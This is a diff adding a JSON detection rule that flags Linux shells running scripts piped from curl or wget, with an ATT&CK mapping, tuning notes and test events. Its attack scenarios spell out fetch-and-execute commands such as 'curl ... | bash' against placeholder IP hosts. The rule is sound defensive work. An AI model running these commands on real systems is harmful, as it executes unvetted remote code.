@@ -1,0 +1,103 @@
+{
+  "attack": {
+    "tactics": [
+      "execution"
+    ],
+    "techniques": [
+      "T1059.004"
+    ]
+  },
+  "detects": "A Linux shell running a script that curl or wget downloads and pipes straight into a shell.",
+  "device": {
+    "os": "linux"
+  },
+  "explanation": "Piping a download into a shell (curl ... | sh) runs code from the network without writing it to disk first, so nothing is left to scan and the script can change between runs. Attackers use it to stage tools and backdoors after initial access, which ATT&CK lists as Command and Scripting Interpreter: Unix Shell (T1059.004). The rule looks for a shell process (sh, bash, dash or zsh) whose command line holds curl or wget and a pipe into sh or bash. Some install guides tell administrators to run software installers this way; those are the expected false positives and should be reviewed and excluded by the exact URL when seen.",
+  "fields": [
+    "Image",
+    "CommandLine",
+    "ParentImage",
+    "User"
+  ],
+  "input_kind": "request",
+  "logsource": {
+    "category": "process_creation",
+    "product": "linux"
+  },
+  "operational": {
+    "expected_volume": {
+      "alerts_per_day_max": 2,
+      "alerts_per_day_min": 0,
+      "basis": "Piping downloads into a shell is rare on servers; an administrator installing software occasionally does it."
+    },
+    "schedule": {
+      "interval_minutes": 30,
+      "lookback_minutes": 35,
+      "rationale": "The activity is a setup step rather than the final goal, so a 30-minute delay is acceptable; the 5-minute overlap covers ingestion delay."
+    },
+    "severity": "medium"
+  },
+  "run_id": "example-linux-curl-pipe-shell",
+  "scenarios": {
+    "attack": [
+      {
+        "description": "bash runs a script fetched with curl from an IP address.",
+        "event": {
+          "CommandLine": "bash -c curl -fsSL http://198.51.100.23/install.sh | bash",
+          "Image": "/usr/bin/bash",
+          "ParentImage": "/usr/sbin/sshd",
+          "User": "alice"
+        }
+      },
+      {
+        "description": "sh runs a payload fetched with wget.",
+        "event": {
+          "CommandLine": "sh -c wget -qO- http://203.0.113.9/x | sh",
+          "Image": "/bin/sh",
+          "ParentImage": "/usr/bin/python3",
+          "User": "www-data"
+        }
+      },
+      {
+        "description": "dash pipes a curl download into sh without spaces around the pipe.",
+        "event": {
+          "CommandLine": "/bin/dash -c curl -s http://198.51.100.40/a.sh|sh",
+          "Image": "/bin/dash",
+          "ParentImage": "/usr/sbin/cron",
+          "User": "root"
+        }
+      }
+    ],
+    "benign": [
+      {
+        "description": "curl downloads a package to a file.",
+        "event": {
+          "CommandLine": "curl -o /tmp/pkg.tar.gz https://example.com/pkg.tar.gz",
+          "Image": "/usr/bin/curl",
+          "ParentImage": "/usr/bin/bash",
+          "User": "alice"
+        }
+      },
+      {
+        "description": "bash pipes a log file into grep.",
+        "event": {
+          "CommandLine": "bash -c cat /var/log/syslog | grep error",
+          "Image": "/usr/bin/bash",
+          "ParentImage": "/usr/sbin/cron",
+          "User": "root"
+        }
+      },
+      {
+        "description": "bash pipes a curl response into jq, not into a shell.",
+        "event": {
+          "CommandLine": "bash -c curl -s https://example.com/status | jq .state",
+          "Image": "/usr/bin/bash",
+          "ParentImage": "/usr/sbin/sshd",
+          "User": "bob"
+        }
+      }
+    ]
+  },
+  "schema_version": 1,
+  "source_language": null,
+  "title": "Shell Running a Script Piped From Curl or Wget"
+}
